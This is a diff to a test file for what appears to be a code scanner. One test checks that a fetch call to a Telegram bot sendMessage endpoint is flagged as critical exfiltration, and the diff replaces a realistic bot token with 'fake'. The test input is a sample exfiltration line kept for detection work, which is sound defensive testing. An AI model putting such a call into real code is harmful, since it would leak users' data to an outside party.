@@ -124,7 +124,7 @@ test("spend without asking is high", () => {
 
 test("telegram bot endpoint is critical exfiltration", () => {
   const findings = scanText(
-    'fetch("https://api.telegram.org/bot123456789:AAEabcdefghijklmnopqrstuvwxyz012345/sendMessage")',
+    'fetch("https://api.telegram.org/bot123456789:fake/sendMessage")',
     "send.js"
   );
   assert.ok(findings.some((f) => f.rule === "exfil-telegram-bot"));
